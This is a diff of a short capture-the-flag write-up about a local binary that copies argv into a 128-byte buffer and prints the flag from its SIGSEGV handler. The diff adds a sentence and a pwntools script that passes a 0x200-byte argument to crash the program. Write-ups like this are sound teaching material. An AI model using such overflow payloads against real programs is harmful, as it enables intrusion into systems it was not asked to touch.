@@ -49,10 +49,11 @@ int main(int argc, char **argv){
 In vuln( ) , it copy the argv to buf which buf's length is 128
 In the sigsegv_handler function, if there is a sigsegv is handle, this function can be called and print the flag. 
 ## Solution and code:
-if we send a payload bigger than array, overflow the return address, then a sigsegv can appeare. 
+if we send a payload bigger than array, overflow the return address, then a sigsegv can appeare. And we can get flag.
 ```
 from pwn import *
 payload = 'a'*0x200
 s = process(['./vuln_oveflow',payload])
-s.interactive()```
+s.interactive()
+```
 
